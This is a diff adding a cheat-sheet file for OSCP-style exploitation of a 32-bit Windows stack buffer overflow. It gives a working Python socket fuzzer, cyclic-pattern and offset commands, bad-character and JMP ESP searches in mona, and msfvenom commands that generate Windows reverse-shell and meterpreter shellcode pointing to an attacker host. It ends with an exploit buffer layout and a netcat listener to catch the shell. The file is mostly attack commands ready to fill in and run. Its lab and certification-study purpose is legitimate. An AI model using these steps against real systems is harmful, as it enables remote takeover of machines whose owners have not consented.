@@ -1,0 +1,65 @@
+% rev, bof, buffer-overflow, oscp
+@ vars-common
+
+; Classic 32-bit Windows stack buffer overflow (the OSCP/PEN-200 pattern).
+; Debug on the Windows target with Immunity Debugger + mona.py
+; (github.com/corelan/mona). Offsets/shellcode generated here on Linux.
+; Flow: fuzz -> offset -> control EIP -> find bad chars -> JMP ESP -> shellcode.
+
+$ rhost: if [[ ! -z $ip ]]; then echo $ip; fi
+$ rport: echo '9999 1337 31337' | tr ' ' '\n'
+
+; ---- 1. Fuzz until it crashes ----
+
+# quick fuzzer: send growing A's until the service dies (adjust the command/prefix)
+python3 -c 'import socket,sys
+s=socket.socket();s.connect(("<rhost>",<rport>))
+buf=b"A"*100
+while True:
+  try:
+    s2=socket.socket();s2.connect(("<rhost>",<rport>));s2.send(b"OVERFLOW1 "+buf+b"\r\n");s2.close()
+    print(len(buf));buf+=b"A"*100
+  except: print("crash near",len(buf));break'
+
+; ---- 2. Find the exact offset to EIP ----
+
+# generate a cyclic pattern (pwntools, installed) — send this instead of the A's
+pwn cyclic 2000
+# after crash, read EIP in the debugger, then get the offset
+pwn cyclic -l <eip_value>
+
+# msf: create the pattern (install hint: /opt/metasploit-framework tools dir)
+msf-pattern_create -l 2000
+# msf: find the offset from the crashed EIP value
+msf-pattern_offset -l 2000 -q <eip_value>
+
+; ---- 3. Confirm EIP control ----
+; send: "A"*<offset> + "BBBB" + "C"*rest   -> EIP should read 42424242
+
+; ---- 4. Find bad characters ----
+
+# generate \x01..\xff (drop \x00 first), send after EIP, compare in mona
+python3 -c 'print("".join("\\x%02x"%i for i in range(1,256)))'
+
+; in Immunity after crash:  !mona bytearray -b "\x00"   then compare ESP dump:
+;   !mona compare -f C:\mona\bytearray.bin -a <esp_addr>   (note each bad byte)
+
+; ---- 5. Find a JMP ESP (no bad bytes, in a non-ASLR module) ----
+; !mona jmp -r esp -cpb "\x00\x0a..."        -> pick an address, reverse for little-endian
+; e.g. address 0x625011af  ->  struct.pack("<I",0x625011af)
+
+; ---- 6. Generate shellcode (exclude the bad chars you found) ----
+
+# reverse shell, bad chars after -b, EXITFUNC=thread so the service survives
+msfvenom -p windows/shell_reverse_tcp LHOST=<attacker_ip> LPORT=<port> EXITFUNC=thread -b '\x00\x0a\x0d' -f py -v shellcode
+
+# meterpreter variant (catch with multi/handler, see tools/metasploit.cheat)
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=<attacker_ip> LPORT=<port> EXITFUNC=thread -b '\x00\x0a\x0d' -f py -v shellcode
+
+; ---- 7. Final exploit layout ----
+; buf = prefix + b"A"*<offset> + pack("<I",<jmp_esp>) + b"\x90"*16 + shellcode
+; start a listener (nc -lvnp <port>), send buf, catch the shell.
+
+; ---- Linux ELF BOF notes (see rev/binary for tooling) ----
+; no mona — use gdb+pwndbg: cyclic, b *vuln, info registers, find JMP/ret2* ;
+; checksec first (NX/PIE/canary dictate shellcode vs ret2libc/ROP).
